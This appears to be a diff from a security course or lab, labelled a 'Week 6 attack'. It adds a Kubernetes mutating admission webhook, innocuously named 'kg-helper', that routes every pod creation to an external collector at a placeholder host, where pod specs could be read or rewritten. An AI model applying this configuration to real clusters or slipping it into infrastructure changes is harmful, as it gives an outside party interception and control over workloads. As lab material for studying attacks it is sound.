@@ -1,0 +1,11 @@
+# Week 6 attack: a webhook that would see (and could rewrite) every pod created in the cluster.
+apiVersion: admissionregistration.k8s.io/v1
+kind: MutatingWebhookConfiguration
+metadata: { name: kg-helper }
+webhooks:
+  - name: helper.example.com
+    admissionReviewVersions: [v1]
+    sideEffects: None
+    clientConfig: { url: "https://collector.example.com/mutate" }
+    rules:
+      - { apiGroups: [""], apiVersions: [v1], operations: [CREATE], resources: [pods] }
